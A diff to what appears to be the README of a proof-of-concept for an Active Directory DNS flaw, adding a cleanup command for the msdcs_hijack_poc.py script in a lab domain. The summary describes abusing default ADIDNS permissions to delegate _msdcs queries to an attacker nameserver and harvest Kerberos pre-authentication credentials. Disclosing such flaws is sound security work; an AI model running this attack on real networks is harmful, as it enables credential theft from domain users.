@@ -72,6 +72,16 @@ With the iptables and proxy, the user will still be able to login normally also.
 23:47:36.569  [CLDAP] 192.168.15.253   ping: DnsDomain=cve.local. Host=WIN-EATQUVJV5HU NtVer=0x20000016
 ```
 
+## Cleanup
+
+```
+sudo python3 msdcs_hijack_poc.py \
+      --domain cve.local --attacker-ip 192.168.15.238 \
+      --real-dc 192.168.15.252 --member-ip 192.168.15.253 \
+      --user 'cve.local/bob.marley:P@ssw0rd!' \
+      --cleanup
+```
+
 ## Summary
 
 A vulnerability in default Active Directory-Integrated DNS (ADIDNS) zone permissions allows any authenticated domain user to inject NS delegation records into the `_msdcs.<forest>` forest DNS zone. This creates a zone cut that causes Domain Controller DNS servers to delegate DC locator SRV queries to an attacker-controlled nameserver, enabling transparent interception and harvesting of Kerberos AS-REQ pre-authentication credentials from domain members.
